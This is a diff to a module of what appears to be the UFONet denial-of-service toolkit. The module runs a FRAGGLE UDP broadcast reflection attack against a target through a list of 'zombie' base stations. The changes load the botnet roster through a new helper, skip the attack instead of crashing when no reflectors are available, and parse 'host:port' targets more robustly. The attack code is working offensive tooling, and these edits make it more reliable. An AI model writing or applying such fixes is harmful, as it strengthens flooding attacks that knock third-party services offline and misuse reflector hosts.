@@ -21,6 +21,7 @@ except ImportError:
     from scapy.all import *
 
 # UFONet UDP broadcast attack (FRAGGLE)
+from core.net import target_host_port
 def randInt():
     x = random.randint(1,65535) # TCP ports
     return x
@@ -49,10 +50,10 @@ def sIP(base_stations): # extract 'base stations'
     return s_zombie_ip
 
 def fraggleize(ip, sport, rounds):
-    f = open('botnet/zombies.txt') # use 'zombies' as 'base stations'
-    base_stations = f.readlines()
-    base_stations = [ base_station.replace('\n','') for base_station in base_stations ]
-    f.close()
+    from core._botnet import roster_for
+    base_stations, _usable = roster_for("BASE-STATIONS", "botnet/zombies.txt", kind="open-redirect")
+    if not _usable: # no open redirects to bounce through (and a missing file
+        return         # used to crash the thread)
     n=0
     try:
         for x in range (0,int(rounds)):
@@ -86,12 +87,9 @@ def fraggleize(ip, sport, rounds):
 class FRAGGLE(object):
     def attacking(self, target, rounds):
         print("[Info] [AI] UDP Broadcast (FRAGGLE) is redirecting: [" , rounds, "base stations ]")
-        if target.startswith('http://'):
-            target = target.replace('http://','')
-            sport = 80
-        elif target.startswith('https://'):
-            target = target.replace('https://','')
-            sport = 443
+        # scheme/path/userinfo stripped and the port defaulted here, so a
+        # bare 'host:port' works instead of dying on UnboundLocalError
+        target, sport = target_host_port(target)
         try:
             ip = socket.gethostbyname(target)
         except (OSError, socket.error, ssl.SSLError):
